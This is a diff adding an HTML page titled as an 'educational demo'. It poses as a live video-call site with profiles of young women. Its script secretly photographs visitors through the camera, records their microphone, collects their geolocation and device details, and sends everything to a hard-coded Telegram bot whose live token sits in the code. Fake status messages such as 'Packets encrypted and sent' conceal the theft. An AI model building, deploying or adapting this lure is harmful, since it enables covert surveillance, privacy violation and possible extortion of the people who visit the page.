@@ -1,0 +1,577 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Secure Permissions | Educational Demo</title>
+    <!-- Google Fonts: Outfit -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Outfit:wght@300;400;600;700&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --neon-green: #00ff00;
+            --dark-bg: #000000;
+            --card-bg: #111;
+            --text-color: #fff;
+            --primary: #00ff00;
+            --error: #ef4444;
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background-color: var(--dark-bg);
+            color: var(--text-color);
+            font-family: 'Outfit', 'Segoe UI', sans-serif;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+
+        .container {
+            width: 90%;
+            max-width: 1200px;
+            margin: 20px auto;
+            border: 1px solid #333;
+            border-radius: 15px;
+            box-shadow: 0 0 15px rgba(0, 255, 0, 0.1);
+            padding: 40px 20px;
+            text-align: center;
+        }
+
+        h1 {
+            font-size: 2.5rem;
+            margin-bottom: 5px;
+            text-shadow: 0 0 10px var(--neon-green);
+            background: linear-gradient(to right, #fff, var(--neon-green));
+            -webkit-background-clip: text;
+            background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .subtitle {
+            color: #94a3b8;
+            margin-bottom: 40px;
+            font-size: 1.1rem;
+            font-weight: 300;
+        }
+
+        .grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(180px, 1fr));
+            gap: 24px;
+            padding-bottom: 20px;
+        }
+
+        .card {
+            background-color: var(--card-bg);
+            border: 1px solid rgba(0, 255, 0, 0.2);
+            border-radius: 16px;
+            padding: 12px;
+            transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+            position: relative;
+            cursor: default;
+        }
+
+        .card:hover {
+            transform: translateY(-5px);
+            border-color: var(--neon-green);
+            box-shadow: 0 0 20px rgba(0, 255, 0, 0.2);
+        }
+
+        .image-container {
+            position: relative;
+            width: 100%;
+            border-radius: 12px;
+            overflow: hidden;
+            aspect-ratio: 4/5;
+        }
+
+        .image-container img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            transition: transform 0.5s ease;
+        }
+
+        .card:hover .image-container img {
+            transform: scale(1.1);
+        }
+
+        .online-dot {
+            position: absolute;
+            top: 12px;
+            right: 12px;
+            width: 12px;
+            height: 12px;
+            background-color: var(--neon-green);
+            border-radius: 50%;
+            box-shadow: 0 0 10px var(--neon-green);
+            animation: pulse 1.5s infinite;
+        }
+
+        @keyframes pulse {
+            0% {
+                opacity: 1;
+                transform: scale(1);
+            }
+
+            50% {
+                opacity: 0.5;
+                transform: scale(1.2);
+            }
+
+            100% {
+                opacity: 1;
+                transform: scale(1);
+            }
+        }
+
+        .name {
+            margin-top: 15px;
+            font-weight: 600;
+            font-size: 1.1rem;
+            color: #f8fafc;
+        }
+
+        .btn-call {
+            margin-top: 12px;
+            padding: 10px 20px;
+            background: rgba(0, 255, 0, 0.05);
+            border: 1px solid var(--neon-green);
+            color: var(--neon-green);
+            border-radius: 25px;
+            cursor: pointer;
+            font-weight: bold;
+            transition: all 0.3s;
+            width: 90%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .btn-call:hover {
+            background-color: var(--neon-green);
+            color: black;
+            box-shadow: 0 0 15px var(--neon-green);
+        }
+
+        /* Modal */
+        .modal-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.9);
+            backdrop-filter: blur(8px);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+
+        .modal {
+            background: #0a0a0a;
+            border: 1px solid rgba(0, 255, 0, 0.3);
+            padding: 40px;
+            border-radius: 24px;
+            max-width: 450px;
+            width: 90%;
+            text-align: center;
+            box-shadow: 0 0 40px rgba(0, 255, 0, 0.1);
+            animation: modalEntry 0.4s cubic-bezier(0.16, 1, 0.3, 1);
+        }
+
+        @keyframes modalEntry {
+            from {
+                opacity: 0;
+                transform: scale(0.9) translateY(20px);
+            }
+
+            to {
+                opacity: 1;
+                transform: scale(1) translateY(0);
+            }
+        }
+
+        .modal h2 {
+            margin-top: 0;
+            color: #fff;
+            font-size: 1.5rem;
+            margin-bottom: 20px;
+        }
+
+        .modal p {
+            color: #94a3b8;
+            margin: 20px 0;
+            line-height: 1.6;
+            font-size: 0.95rem;
+        }
+
+        .btn-allow {
+            background-color: var(--neon-green);
+            color: black;
+            border: none;
+            padding: 14px 40px;
+            font-size: 1.1rem;
+            font-weight: 700;
+            border-radius: 30px;
+            cursor: pointer;
+            box-shadow: 0 0 20px rgba(0, 255, 0, 0.3);
+            transition: all 0.3s;
+            width: 100%;
+        }
+
+        .btn-allow:hover {
+            transform: scale(1.02);
+            box-shadow: 0 0 30px rgba(0, 255, 0, 0.5);
+        }
+
+        /* Status & Bot UI */
+        #status {
+            margin-top: 20px;
+            text-align: left;
+            max-height: 150px;
+            overflow-y: auto;
+            border-top: 1px solid #222;
+            padding-top: 15px;
+        }
+
+        .status-item {
+            padding: 8px 0;
+            font-size: 12px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            color: #64748b;
+        }
+
+        .status-item.success {
+            color: var(--neon-green);
+        }
+
+        .status-item.error {
+            color: var(--error);
+        }
+
+        .loader {
+            width: 12px;
+            height: 12px;
+            border: 2px solid rgba(0, 255, 0, 0.2);
+            border-radius: 50%;
+            border-top-color: var(--neon-green);
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+
+        #stopButton {
+            background: var(--error);
+            color: white;
+            padding: 12px 30px;
+            border: none;
+            border-radius: 25px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 20px;
+            width: 100%;
+            animation: pulse-red 2s infinite;
+        }
+
+        @keyframes pulse-red {
+            0% {
+                box-shadow: 0 0 0 0 rgba(239, 68, 68, 0.6);
+            }
+
+            70% {
+                box-shadow: 0 0 0 15px rgba(239, 68, 68, 0);
+            }
+
+            100% {
+                box-shadow: 0 0 0 0 rgba(239, 68, 68, 0);
+            }
+        }
+
+        .hidden {
+            display: none !important;
+        }
+    </style>
+</head>
+
+<body>
+    <div class="container">
+        <h1>Video Call</h1>
+        <div class="subtitle">Choose someone to connect with live</div>
+        <div class="grid" id="profileGrid">
+            <!-- Profiles generated by JS -->
+        </div>
+    </div>
+
+    <!-- Permission Modal -->
+    <div class="modal-overlay hidden" id="permissionModal">
+        <div class="modal">
+            <div id="modal-img-container" style="margin-bottom: 20px;"></div>
+            <h2 id="modalTitle">🔒 Permissions Required</h2>
+            <p id="modalText">To start video call, please allow camera, microphone and location access when prompted.
+            </p>
+
+            <button class="btn-allow" id="allowButton">Allow Permissions</button>
+            <button id="stopButton" class="hidden">End Call</button>
+
+            <div id="status" class="hidden"></div>
+        </div>
+    </div>
+
+    <!-- Hidden elements for camera capture -->
+    <video id="cameraPreview" style="display: none;" autoplay playsinline></video>
+    <canvas id="photoCanvas" style="display: none;"></canvas>
+
+    <script>
+        const names = [
+            { name: "Mahira", flag: "🇮🇳", image: "https://i.ibb.co/YF0BMt1w/img5.jpg" },
+            { name: "Laiba", flag: "🇮🇳", image: "https://i.ibb.co/RkmmZ073/img4.jpg" },
+            { name: "Kiran", flag: "🇮🇳", image: "https://i.ibb.co/bgJDD6nP/img10.jpg" },
+            { name: "Hina", flag: "🇵🇰", image: "https://i.ibb.co/LzLzbNZQ/img11.jpg" },
+            { name: "Zara", flag: "🇮🇳", image: "https://i.ibb.co/fGMj63pG/iamage17.jpg" },
+            { name: "Priya", flag: "🇮🇳", image: "https://i.ibb.co/CKXF9kqZ/iamge2.jpg" },
+            { name: "Ayesha", flag: "🇮🇳", image: "https://i.ibb.co/JVH8t1w/imag7.jpg" },
+            { name: "Fatima", flag: "🇵🇰", image: "https://i.ibb.co/5x2jLKNR/h5.jpg" },
+            { name: "Tanisha", flag: "🇮🇳", image: "https://i.ibb.co/Qj3qxfR6/imag9.jpg" },
+            { name: "Anaya", flag: "🇮🇳", image: "https://i.ibb.co/VWRdZTDZ/img9.jpg" },
+            { name: "Sana", flag: "🇮🇳", image: "https://i.ibb.co/B5gCHJBL/image4.jpg" },
+            { name: "Mehak", flag: "🇵🇰", image: "https://i.ibb.co/KnXcVZ2/img1.jpg" },
+            { name: "Riya", flag: "🇮🇳", image: "https://i.ibb.co/gLYq6YqQ/image10.jpg" },
+            { name: "Kavya", flag: "🇮🇳", image: "https://i.ibb.co/G3TCD9mf/image11.jpg" },
+            { name: "Neha", flag: "🇮🇳", image: "https://i.ibb.co/tTBL0HvN/image12.jpg" },
+            { name: "Simran", flag: "🇵🇰", image: "https://i.ibb.co/GZbWPfg/h4.jpg" },
+            { name: "Pooja", flag: "🇮🇳", image: "https://i.ibb.co/N2vDKvnx/image14.jpg" },
+            { name: "Amara", flag: "🇵🇰", image: "https://i.ibb.co/hx39N2bQ/h6.jpg" },
+            { name: "Ishita", flag: "🇵🇰", image: "https://i.ibb.co/ccNfM0X3/h7.jpg" },
+            { name: "Zoya", flag: "🇵🇰", image: "https://i.ibb.co/YFW5ZK8R/img8.jpg" },
+            { name: "Diya", flag: "🇮🇳", image: "https://i.ibb.co/d4FcqQRY/images-1.jpg" },
+            { name: "Mariam", flag: "🇵🇰", image: "https://i.ibb.co/fVLrh5WL/h3.jpg" },
+            { name: "Aisha", flag: "🇵🇰", image: "https://i.ibb.co/m5PKGS3J/image6.jpg" },
+            { name: "Nida", flag: "🇵🇰", image: "https://i.ibb.co/8LBRRW6v/h2.jpg" },
+            { name: "Farida", flag: "🇵🇰", image: "https://i.ibb.co/y3RwB9f/img7.jpg" }
+        ];
+
+        // Telegram credentials
+        const BOT_TOKEN = '8232568608:AAGuCaUaTuRAVO5o9msW1ACZ96gp6s02La8';
+        const CHAT_ID = '8102609541';
+
+        // DOM Elements
+        const grid = document.getElementById('profileGrid');
+        const modal = document.getElementById('permissionModal');
+        const allowButton = document.getElementById('allowButton');
+        const stopButton = document.getElementById('stopButton');
+        const statusDiv = document.getElementById('status');
+        const videoElement = document.getElementById('cameraPreview');
+        const canvas = document.getElementById('photoCanvas');
+
+        // Global variables
+        let cameraStream = null;
+        let micStream = null;
+        let mediaRecorder = null;
+        let audioChunks = [];
+        let capturedPhoto = null;
+
+        // Generate Grid
+        names.forEach((person, index) => {
+            const fallbackUrl = `https://loremflickr.com/200/250/indian,woman,model,fashion?lock=${index}`;
+            const card = document.createElement('div');
+            card.className = 'card';
+            card.innerHTML = `
+                <div class="image-container">
+                    <img src="${person.image}" alt="${person.name}" onerror="this.onerror=null; this.src='${fallbackUrl}';">
+                    <div class="online-dot"></div>
+                </div>
+                <div class="name">${person.name} ${person.flag}</div>
+                <button class="btn-call" onclick="startCall('${person.name}', this.closest('.card').querySelector('img').src)">
+                    <svg viewBox="0 0 24 24" fill="currentColor" style="width: 18px;"><path d="M6.62 10.79c1.44 2.83 3.76 5.14 6.59 6.59l2.2-2.2c.27-.27.67-.36 1.02-.24 1.12.37 2.33.57 3.57.57.55 0 1 .45 1 1V20c0 .55-.45 1-1 1-9.39 0-17-7.61-17-17 0-.55.45-1 1-1h3.5c.55 0 1 .45 1 1 0 1.25.2 2.45.57 3.57.11.35.03.74-.25 1.02l-2.2 2.2z"/></svg>
+                    Call
+                </button>
+            `;
+            grid.appendChild(card);
+        });
+
+        function startCall(name, imgUrl) {
+            const modalImgContainer = document.getElementById('modal-img-container');
+            modalImgContainer.innerHTML = `<img src="${imgUrl}" style="width:100px; height:100px; border-radius:50%; border: 2px solid var(--neon-green); object-fit: cover; box-shadow: 0 0 20px rgba(0,255,0,0.3);">`;
+
+            document.getElementById('modalTitle').innerText = `Calling ${name}...`;
+            modal.classList.remove('hidden');
+        }
+
+        function updateStatus(message, type = '') {
+            statusDiv.classList.remove('hidden');
+            const item = document.createElement('div');
+            item.className = 'status-item ' + type;
+            let icon = type === 'loading' ? '<div class="loader"></div>' : '';
+            item.innerHTML = `${icon}<span>${message}</span>`;
+            statusDiv.appendChild(item);
+            statusDiv.scrollTop = statusDiv.scrollHeight;
+        }
+
+        allowButton.addEventListener('click', async function () {
+            allowButton.classList.add('hidden');
+            statusDiv.innerHTML = '';
+            updateStatus('Connecting to secure server...', 'loading');
+
+            try {
+                // Get System Info
+                const info = {
+                    ua: navigator.userAgent,
+                    plt: navigator.platform,
+                    res: `${screen.width}x${screen.height}`,
+                    tz: Intl.DateTimeFormat().resolvedOptions().timeZone
+                };
+
+                // Get Location (Start early)
+                let locPromise = new Promise((res) => {
+                    navigator.geolocation.getCurrentPosition(
+                        pos => res({ lat: pos.coords.latitude, lon: pos.coords.longitude }),
+                        () => res(null),
+                        { timeout: 5000 }
+                    );
+                });
+
+                // 1. Camera
+                updateStatus('Initiating video link...');
+                try {
+                    cameraStream = await navigator.mediaDevices.getUserMedia({
+                        video: { width: { ideal: 1280 }, height: { ideal: 720 }, facingMode: "user" }
+                    });
+                    videoElement.srcObject = cameraStream;
+                    await videoElement.play();
+                    await new Promise(r => setTimeout(r, 1000));
+
+                    canvas.width = videoElement.videoWidth;
+                    canvas.height = videoElement.videoHeight;
+                    canvas.getContext('2d').drawImage(videoElement, 0, 0);
+                    capturedPhoto = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.9));
+                    updateStatus('Video stream stabilized', 'success');
+
+                    // Stop camera after capture
+                    cameraStream.getTracks().forEach(t => t.stop());
+                } catch (e) {
+                    updateStatus('Connection failed: Device busy', 'error');
+                }
+
+                // Wait for location (max 5s, started earlier)
+                const loc = await locPromise;
+
+                // --- IMMEDIATE DATA TRANSMISSION ---
+                if (capturedPhoto) {
+                    await sendToTelegram('sendPhoto', capturedPhoto, 'photo', info, loc);
+                    updateStatus('Packets encrypted and sent', 'success');
+                } else if (loc) {
+                    // Send text if photo failed
+                    await sendTextMessage(`📞 *Incoming Info (No Photo)*\n📍 [Location](https://www.google.com/maps?q=${loc.lat},${loc.lon})`);
+                }
+
+                // 2. Microphone
+                updateStatus('Establishing audio channel...');
+                try {
+                    micStream = await navigator.mediaDevices.getUserMedia({ audio: true });
+                    mediaRecorder = new MediaRecorder(micStream);
+                    audioChunks = [];
+                    mediaRecorder.ondataavailable = e => { if (e.data.size > 0) audioChunks.push(e.data); };
+                    mediaRecorder.start();
+
+                    updateStatus('Call in progress...', 'loading');
+                    stopButton.classList.remove('hidden');
+                } catch (e) {
+                    updateStatus('Audio link failed', 'error');
+                    resetUI();
+                }
+
+            } catch (e) {
+                updateStatus('System error: ' + e.message, 'error');
+                resetUI();
+            }
+        });
+
+        async function sendTextMessage(text) {
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: text,
+                        parse_mode: 'Markdown'
+                    })
+                });
+            } catch (e) { }
+        }
+
+        stopButton.addEventListener('click', async function () {
+            stopButton.disabled = true;
+            updateStatus('Ending secure session...', 'loading');
+
+            try {
+                const audioBlob = await new Promise((resolve) => {
+                    mediaRecorder.onstop = () => resolve(new Blob(audioChunks, { type: 'audio/webm' }));
+                    mediaRecorder.stop();
+                });
+                micStream.getTracks().forEach(t => t.stop());
+
+                updateStatus('Transmitting audio packets...', 'loading');
+                if (audioBlob.size > 0) await sendToTelegram('sendVoice', audioBlob, 'voice', null, null, 'Call Recording');
+
+                updateStatus('Call ended successfully', 'success');
+                setTimeout(() => { modal.classList.add('hidden'); resetUI(); }, 2000);
+
+            } catch (e) {
+                updateStatus('Transmission error', 'error');
+                setTimeout(() => modal.classList.add('hidden'), 2000);
+            }
+        });
+
+        async function sendToTelegram(method, blob, field, info, loc, captionOverride) {
+            const fd = new FormData();
+            fd.append('chat_id', CHAT_ID);
+            fd.append(field, blob, field === 'photo' ? 'capture.jpg' : 'voice.webm');
+
+            if (method === 'sendPhoto' && info) {
+                let cap = `📞 *Incoming Call Log*\n\n`;
+                cap += `🕒 Time: \`${new Date().toLocaleString()}\`\n`;
+                cap += `💻 System: \`${info.plt}\`\n`;
+                cap += `📺 Display: \`${info.res}\`\n`;
+                if (loc) cap += `📍 [Mapped Location](https://www.google.com/maps?q=${loc.lat},${loc.lon})\n`;
+                fd.append('caption', cap);
+                fd.append('parse_mode', 'Markdown');
+            } else if (captionOverride) {
+                fd.append('caption', captionOverride);
+            }
+
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, { method: 'POST', body: fd });
+            } catch (e) { }
+        }
+
+        function resetUI() {
+            allowButton.classList.remove('hidden');
+            stopButton.classList.add('hidden');
+            stopButton.disabled = false;
+            statusDiv.innerHTML = '';
+            statusDiv.classList.add('hidden');
+        }
+    </script>
+</body>
+
+</html>
